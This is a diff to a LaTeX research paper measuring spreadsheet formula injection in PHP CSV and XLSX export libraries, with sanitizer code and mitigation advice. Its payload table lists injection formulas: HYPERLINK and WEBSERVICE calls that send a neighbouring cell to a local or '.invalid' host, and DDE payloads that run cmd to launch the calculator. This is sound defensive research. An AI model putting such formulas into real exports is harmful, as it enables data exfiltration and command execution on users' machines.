@@ -9,6 +9,8 @@
 \usepackage{cite}
 \usepackage{amsmath}
 \usepackage{graphicx}
+\usepackage{tikz}
+\usetikzlibrary{arrows.meta, positioning}
 \usepackage{booktabs}
 \usepackage{listings}
 \usepackage{xcolor}
@@ -16,17 +18,26 @@
 \usepackage[utf8]{inputenc}
 \usepackage{url}
 \usepackage[hidelinks]{hyperref}
+\usepackage{enumitem}
 
 % Pro češtinu odkomentuj:
 % \usepackage[czech]{babel}
 
 \lstset{
-  basicstyle=\footnotesize\ttfamily,
+  basicstyle=\scriptsize\ttfamily,
   breaklines=true,
   columns=fullflexible,
   frame=single,
+  framesep=4pt,
+  xleftmargin=5pt,
+  xrightmargin=3pt,
   showstringspaces=false,
   language=PHP,
+  captionpos=t,
+  abovecaptionskip=4pt,
+  belowcaptionskip=7pt,
+  aboveskip=12pt,
+  belowskip=8pt,
 }
 \newcommand{\code}[1]{\texttt{#1}}
 
@@ -77,12 +88,11 @@ that writes untrusted data into the export.
 
 This paper studies the problem specifically for PHP exports and treats it as a
 measurement question rather than a survey. The contributions are:
-\begin{itemize}
+\begin{itemize}[nosep,leftmargin=1.3em]
   \item a reusable payload set covering four effect categories and six trigger characters;
   \item a comparison of four PHP export libraries and their built-in protections;
-  \item an own, format-aware sanitizer written from scratch;
-  \item a two-layer measurement that separates library behavior from client behavior; and
-  \item a timeline relating spreadsheet-client defenses to product versions.
+  \item an own, format-aware sanitizer written from scratch; and
+  \item a two-layer measurement separating library from client behavior, with a timeline of client defenses by version.
 \end{itemize}
 
 % ===========================================================================
@@ -100,7 +110,34 @@ sign, plus, minus, at sign, and in some cases a leading tab or carriage return
 that precedes the trigger. Beyond plain evaluation, three functions are of
 particular interest: \code{HYPERLINK} and \code{WEBSERVICE}, which can carry
 data to an external URL, and Dynamic Data Exchange (DDE), which can launch an
-external process.
+external process. The three differ in how much user interaction they require.
+\code{HYPERLINK} produces a clickable link and sends the request only when the
+link is followed; \code{WEBSERVICE} issues an HTTP request automatically once
+external content is enabled, without a click~\cite{mswebservice}; and DDE asks
+the operating system to start a separate program. A payload can also reference a
+neighbouring cell, so a single formula can smuggle another field of the same row
+(for example a name or an e-mail address) into the outgoing URL.
+
+A naive defense that merely rejects a value whose first character is a formula
+trigger is brittle, because a leading tab or carriage return is stripped or
+ignored by the spreadsheet but still precedes the trigger, so the value is
+treated as text by the filter and as a formula by the client. The activation
+surface also depends on the file format. In CSV the client re-parses every cell
+as text at open time, so any trigger character can arm a formula, whereas an
+XLSX file stores an explicit cell type and a library typically marks only an
+\code{=}-prefixed value as a formula. This asymmetry is central to the
+measurement that follows.
+
+Formula evaluation is not confined to the client. A server that loads an
+uploaded spreadsheet with a library whose calculation engine is enabled may
+evaluate the embedded formula itself, turning the flaw into remote code
+execution on the host rather than on the victim's workstation~\cite{portswigger}.
+This paper focuses on the client-side export path, but the server-side variant
+shares the same root cause: untrusted text written into a cell without an
+explicit, non-formula type. While the vulnerability class is well documented,
+the concrete behaviour of individual PHP export libraries and their built-in
+protections has been described far less systematically than the attack itself,
+which is the gap this measurement addresses.
 
 Spreadsheet clients have added defenses over time, and these defenses are
 version dependent. Table~\ref{tab:timeline} lists the relevant milestones.
@@ -139,6 +176,38 @@ victim and the most direct test of the export path.
 
 % ===========================================================================
 \section{Methodology}
+The measurement follows a single pipeline, shown in Fig.~\ref{fig:pipeline}. One
+validated set of inputs flows through every generator, and each resulting file is
+then observed independently on the file layer and on the application layer. Keeping
+the inputs and the pipeline fixed means that the only variables are the export
+library, the export mode, and the spreadsheet client.
+
+\begin{figure*}[t]
+\centering
+\resizebox{\textwidth}{!}{%
+\begin{tikzpicture}[
+  font=\footnotesize,
+  box/.style={draw, rounded corners, align=center, inner sep=4pt, minimum height=12mm, text width=2.7cm},
+  wbox/.style={draw, rounded corners, align=center, inner sep=4pt, minimum height=12mm, text width=4.6cm},
+  arr/.style={-{Latex[length=2.2mm]}, thick}
+]
+\node[box] (data) {\textbf{Data}\\ \code{payloads.json} (13)\\ \code{legit.json} (6)};
+\node[box, right=9mm of data] (val) {\code{data.php}\\ load + validate\\ fields; URL host};
+\node[box, right=9mm of val] (gen) {\textbf{Generators}\\ 4 libraries\\ $\times$ up to 3 modes};
+\node[box, right=9mm of gen] (out) {\code{output/}\\ \code{*.csv}, \code{*.xlsx}};
+\node[wbox, above right=1mm and 11mm of out] (file) {\textbf{File layer}\\ \code{inspect\_xlsx.php} reads the \code{<f>} element $\rightarrow$ \code{cell\_types.csv}};
+\node[wbox, below right=1mm and 11mm of out] (app) {\textbf{Application layer}\\ open in Excel / LibreOffice $\rightarrow$ codes S/D/N/E; \code{listener.php} confirms exfiltration $\rightarrow$ \code{app\_results.csv}};
+\draw[arr] (data) -- (val);
+\draw[arr] (val) -- (gen);
+\draw[arr] (gen) -- (out);
+\draw[arr] (out.east) -- (file.west);
+\draw[arr] (out.east) -- (app.west);
+\end{tikzpicture}%
+}
+\caption{Measurement pipeline: the same validated inputs flow through every
+generator, and each output file is observed on two independent layers.}
+\label{fig:pipeline}
+\end{figure*}
 
 \subsection{Payload Set}
 The payload set is stored as data separate from code so that every generator
@@ -163,9 +232,9 @@ P004 & \code{@}    & formula\_eval      & At-triggered formula           & \code
 P005 & tab         & formula\_eval      & Leading tab bypasses first-char check & \code{\textbackslash t=1+1} \\
 P006 & cr          & formula\_eval      & Leading CR bypasses first-char check  & \code{\textbackslash r=1+1} \\
 P007 & space       & formula\_eval      & Leading space, control case (expect text) & \code{\textvisiblespace =1+1} \\
-P008 & \code{=}    & link\_exfiltration & Link carries neighbor cell in URL & \code{=HYPERLINK("http://127.0.0.1:8000/?d="\&B2,"Detail")} \\
-P009 & \code{+}    & link\_exfiltration & Exfiltration link, plus trigger & \code{+HYPERLINK("http://exfil.invalid/?d="\&C2,"Detail")} \\
-P010 & \code{=}    & external\_request  & Automatic external request with data & \code{=WEBSERVICE("http://127.0.0.1:8000/?d="\&B2)} \\
+P008 & \code{=}    & link\_exfiltration & Link carries neighbor cell in URL & \texttt{=HYPERLINK(\allowbreak"http://127.0.0.1:8000\allowbreak/?d="\&B2,\allowbreak"Detail")} \\
+P009 & \code{+}    & link\_exfiltration & Exfiltration link, plus trigger & \texttt{+HYPERLINK(\allowbreak"http://exfil.invalid\allowbreak/?d="\&C2,\allowbreak"Detail")} \\
+P010 & \code{=}    & external\_request  & Automatic external request with data & \texttt{=WEBSERVICE(\allowbreak"http://127.0.0.1:8000\allowbreak/?d="\&B2)} \\
 P011 & \code{=}    & dde                & DDE launching calculator (benign proof) & \code{=cmd|' /C calc'!A0} \\
 P012 & \code{@}    & dde                & DDE, at trigger & \code{@SUM(1+1)*cmd|' /C calc'!A0} \\
 P013 & \code{-}    & dde                & DDE, minus trigger & \code{-2+3+cmd|' /C calc'!A0} \\
@@ -193,8 +262,35 @@ opened, recorded with the codes in Table~\ref{tab:appresults}. DDE payloads are
 exported to a separate file because a DDE dialog in Excel applies to the whole
 workbook and could not otherwise be attributed to a single payload.
 
+\subsection{Confirming Exfiltration}
+For the link and external-request categories, inferring success from the cell
+alone would be weak evidence. We therefore run a small local HTTP listener (the
+PHP built-in server with a one-file router) on \code{127.0.0.1:8000}. Each payload
+in these categories builds its URL from a neighbouring cell of the same row, so a
+request arriving at the listener with that smuggled value is direct proof that
+the formula read another field and carried it out of the workbook. The listener
+records every request and answers \code{OK}, which also makes the \code{WEBSERVICE}
+result visible in the cell. This distinguishes a formula that merely evaluates
+from one that actually exfiltrates data.
+
+\subsection{Safety and Reproducibility}
+Because the payloads are live, the experiment is constrained so that it cannot
+reach anything outside the test machine. The data loader rejects any payload
+whose URL points anywhere other than \code{127.0.0.1} or a \code{.invalid} host,
+so no generator can produce a file that contacts a real server. The DDE payloads
+launch the local calculator as a benign, visible proof of process execution
+rather than a harmful command, and the evaluation payloads compute trivial
+arithmetic. Inputs are stored as data separate from code, library versions are
+pinned in \code{composer.lock} (Table~\ref{tab:env}), and all files are generated
+and opened only on the local workstation, which keeps the file layer fully
+reproducible and the application layer repeatable under the stated conditions.
+
 \subsection{Environment}
-\begin{table}[t]
+All measurements were taken in a single, fixed environment. The exact component
+versions, including the pinned export libraries and the spreadsheet-client builds,
+are listed in Table~\ref{tab:env}.
+
+\begin{table}[b]
 \caption{Measurement environment}
 \label{tab:env}
 \centering
@@ -231,7 +327,7 @@ trigger character with an apostrophe, but leaves values that are a complete
 valid number unchanged. For XLSX it does not alter the value; the generator
 writes the cell with an explicit string type.
 
-\begin{lstlisting}[caption={Core of the CSV sanitizer},label={lst:san}]
+\begin{lstlisting}[float,floatplacement=tbp,caption={Core of the CSV sanitizer},label={lst:san}]
 const CSV_FORMULA_TRIGGERS = ['=', '+', '-', '@', "\t", "\r"];
 const CSV_NUMBER_PATTERN = '/^-?\d+(\.\d+)?$/D';
 
@@ -246,8 +342,36 @@ function sanitize_csv_value(string $value): string {
 }
 \end{lstlisting}
 
+The number pattern is anchored with the \code{D} modifier so that a trailing
+newline cannot sneak past it; without it a value such as \code{-150\textbackslash n}
+would match and be left unescaped. The CSV branch deliberately does nothing to a
+value that is a complete number, which bounds the cosmetic damage to legitimate
+data (Section~\ref{sec:results}). For XLSX the sanitizer leaves the string
+untouched and the generator writes the cell with an explicit string type, so no
+apostrophe is ever shown to the user. Listing~\ref{lst:xlsx} shows this for
+OpenSpout; the PhpSpreadsheet variant uses \code{setCellValueExplicit} with
+\code{DataType::TYPE\_STRING} to the same effect.
+
+\begin{lstlisting}[float,floatplacement=tbp,caption={XLSX neutralization via an explicit string cell (OpenSpout)},label={lst:xlsx}]
+$writer->addRow(new Row(array_map(
+    fn (string $v) => new StringCell($v),
+    $row
+)));
+\end{lstlisting}
+
+The two built-in protections under test are invoked exactly as their libraries
+document them: \code{league/csv}'s \code{EscapeFormula} formatter for
+CSV~\cite{leaguecsv}, and PhpSpreadsheet's explicit string cell type for
+XLSX~\cite{phpspreadsheet}. The inspector decides the file-layer result by
+reading the worksheet XML directly and testing whether the note cell carries an
+\code{<f>} (formula) child, which is an objective property of the file rather than
+a rendering of it. The PHPUnit suite asserts that the sanitizer neutralizes every
+payload and, in the same run, emits the legitimate-value impact table used in the
+results, so that table is a test artifact rather than a hand-made one.
+
 % ===========================================================================
 \section{Results}
+\label{sec:results}
 
 \subsection{File Layer: Formula vs. Text}
 Table~\ref{tab:celltypes} shows how each XLSX library stored each payload in
@@ -298,7 +422,7 @@ causes the client to evaluate every trigger character whereas XLSX arms only
 default in both clients.
 
 \begin{table*}[t]
-\caption{Application-layer outcome by exported file (default export mode). Codes: S evaluated silently, D evaluated after a dialog, N shown as text, E recognized as formula but errored/blocked (\texttt{\#NAME?}, \texttt{\#BLOCKED!}, \texttt{Err:509}). Built-in protections and the own sanitizer (\texttt{*\_sanitized}, \texttt{*\_explicit}, \texttt{*\_escape}) yielded N for every payload in both applications and are collapsed into the last row.}
+\caption{Application-layer outcome by exported file (default export mode)}
 \label{tab:appresults}
 \centering
 \footnotesize
@@ -321,6 +445,13 @@ PhpSpreadsheet XLSX, DDE & all $\rightarrow$ N (stored as text) & all $\rightarr
 Protections \& own sanitizer (all files) & N for every payload & N for every payload \\
 \bottomrule
 \end{tabular}
+\\[3pt]
+\raggedright\footnotesize Codes: S~evaluated silently, D~evaluated after a
+dialog, N~shown as text, E~recognized as formula but errored/blocked
+(\texttt{\#NAME?}, \texttt{\#BLOCKED!}, \texttt{Err:509}). Built-in protections
+and the own sanitizer (\texttt{*\_sanitized}, \texttt{*\_explicit},
+\texttt{*\_escape}) yielded N for every payload in both applications and are
+collapsed into the last row.
 \end{table*}
 
 \subsection{Cost of Sanitization on Legitimate Values}
@@ -373,6 +504,29 @@ human: the real security gates can be dismissed with a single click, and a user
 who does so defeats an otherwise effective defense.
 
 % ===========================================================================
+\section{Mitigation and Recommendations}
+\label{sec:mitigation}
+The measurement leads to a short set of recommendations for developers who export
+untrusted data. First, neutralize at the export boundary and do not rely on the
+spreadsheet client: the client defenses observed here are effective but
+version-dependent and, for the real security gates, dismissable with a single
+click, so they are a last line rather than the control. Second, choose the
+neutralization to match the format. For XLSX, write every untrusted value with an
+explicit string cell type; this disarms all trigger characters and leaves no
+visible artifact. For CSV, prefix any value that begins with a trigger character
+with an apostrophe, but exempt values that are a complete number so that
+legitimate numeric data is not altered. Third, treat library defaults as unsafe
+for untrusted input: a default call to a CSV or XLSX writer in our measurement
+produced an executable \code{=}-prefixed formula, and the built-in protection has
+to be selected explicitly. Fourth, be aware that a library's formula encoding is
+security-relevant: the same \code{WEBSERVICE} payload executes when written in the
+modern \code{\_xlfn} form and errors in the legacy form, so the choice of library
+and version changes the exposure even without any configuration difference.
+Finally, verify both layers: a file-layer check (is the cell stored as text?) is
+cheap, deterministic, and catches regressions that an occasional manual open would
+miss.
+
+% ===========================================================================
 \section{Limitations}
 The study has several limitations. Files were generated locally and therefore
 carried no Mark of the Web, so Protected View was not exercised; this is the
@@ -412,6 +566,9 @@ confirms exfiltration for every payload rather than by demonstration.
 \bibitem{extcontent} Microsoft, ``Block or unblock external content in Office documents.'' [Online]. Available: \url{https://support.microsoft.com/en-us/topic/10204ae0-0621-411f-b0d6-575b0847a795}
 \bibitem{protectedview} Microsoft, ``Protected View in Office 2010.'' [Online]. Available: \url{https://learn.microsoft.com/en-us/archive/blogs/office2010/protected-view-in-office-2010}
 \bibitem{lotdf114878} The Document Foundation, ``Bug 114878 -- Add option to CSV import to disable formula injection.'' [Online]. Available: \url{https://bugs.documentfoundation.org/show_bug.cgi?id=114878}
+\bibitem{mswebservice} Microsoft, ``WEBSERVICE function.'' [Online]. Available: \url{https://support.microsoft.com/en-us/office/webservice-function-0546a35a-ecc6-4739-aed7-c0b7ce1562c4}
+\bibitem{leaguecsv} The League of Extraordinary Packages, ``CSV -- Preventing Formula Injection.'' [Online]. Available: \url{https://csv.thephpleague.com/9.0/interoperability/escape-formula-injection}
+\bibitem{phpspreadsheet} PHPOffice, ``PhpSpreadsheet Documentation.'' [Online]. Available: \url{https://phpspreadsheet.readthedocs.io}
 \end{thebibliography}
 
 \end{document}
